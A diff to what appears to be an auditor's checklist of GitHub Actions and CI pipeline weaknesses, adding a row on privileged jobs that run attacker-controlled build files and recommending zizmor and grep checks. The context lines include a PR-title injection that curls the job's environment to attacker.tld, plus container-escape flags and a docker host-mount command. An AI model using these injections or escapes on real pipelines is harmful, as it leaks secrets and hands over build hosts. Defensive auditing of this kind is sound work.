@@ -55,7 +55,8 @@ or another trigger such as `issue_comment`. Check recent run logs before claimin
 | `on: pull_request_target` (or `workflow_run`) **and** `actions/checkout` with `ref: ${{ github.event.pull_request.head.sha }}` then `run:` / build steps | runs fork PR code with the base repo's secrets and write token ("pwn request") | not something to prove on their repo — see below |
 | `run:` lines interpolating `${{ github.event.issue.title }}`, `.body`, `.pull_request.title`, `.head_ref`, `.comment.body`, `.review.body`, `github.event.pages.*.page_name`, commit messages | shell injection: a PR title like `"; curl attacker.tld/$(env|base64 -w0) #` runs in the job | |
 | `issue_comment` triggers that run commands from comments without an author-association check | any user triggers privileged runs | |
-| Self-hosted runners (`runs-on: self-hosted`) on public repos | fork PRs execute on the company's machine/network | |
+| A privileged job that checks out untrusted code and then only runs *its own* commands: `make`, `npm ci`, `pip install .`, `pytest`, `gradle`, `pre-commit`, a linter | the workflow looks clean, but the attacker's branch supplies what those commands run: `Makefile`, `package.json` scripts and `.npmrc`, `setup.py`, `conftest.py`, `build.gradle`, `.pre-commit-config.yaml`, `Dangerfile`, `jest`/`eslint` config, a local `uses: ./action`. Same on GitLab, Buildkite, Jenkins and CircleCI | name the command, the file it reads and who may change that file; prove it in your own copy of the pipeline |
+| Self-hosted runners (`runs-on: self-hosted`) on public repos | fork PRs execute on the company's machine/network, and what a job leaves behind meets the next one unless runners are thrown away | |
 | `actions/cache` keys shared between untrusted and release workflows | cache poisoning into release builds | |
 | Job container options accepted from workflow files (`container.options`, services options) on Gitea/act runners | `--pid=host --ipc=host --cap-add=SYS_ADMIN --security-opt seccomp=unconfined` → `nsenter -t 1 -a` host root; "privileged: false" only forces the flag off (Gitea runner CVE-2026-73802, CVSS 9.9; act CVE-2026-58053) | `capsh --print`, `ps -ef` showing host processes |
 | Runner user in the `docker` group | equals root: `docker run --privileged -v /:/host` defeats Harden-Runner `disable-sudo` (CVE-2025-32955) | `groups`, `ls -l /var/run/docker.sock` |
@@ -66,10 +67,13 @@ or another trigger such as `issue_comment`. Check recent run logs before claimin
 | Untrusted text written to a file that a later step `source`s, `eval`s, or passes to `bash -c` / `node -e` | second-order injection | |
 | Artifacts from a fork-triggered workflow downloaded and executed/extracted by a privileged `workflow_run` job | artifact poisoning: zip slip or a planted script in the trusted job | |
 
-Static check: `opengrep` / `semgrep` rules for GitHub Actions (`p/github-actions`)
-over the cloned `.github/workflows`, or grep:
+Static check of a cloned repo, then grep for what it can't judge. `zizmor` finds the risky
+triggers, injections and cache or artifact mistakes in the table; it doesn't follow a `run:`
+into the Makefile or script it calls, so do that yourself. Its unpinned-action and
+permission warnings are hardening, not findings.
 
 ```bash
+zizmor --offline --min-severity medium <repo>
 rg -n 'pull_request_target|workflow_run|\$\{\{\s*github\.event\.(issue|pull_request|comment|review|head_commit|pages)' .github/workflows
 rg -n 'GITHUB_ENV|GITHUB_OUTPUT|exportVariable|setOutput|download-artifact' .github/workflows
 ```
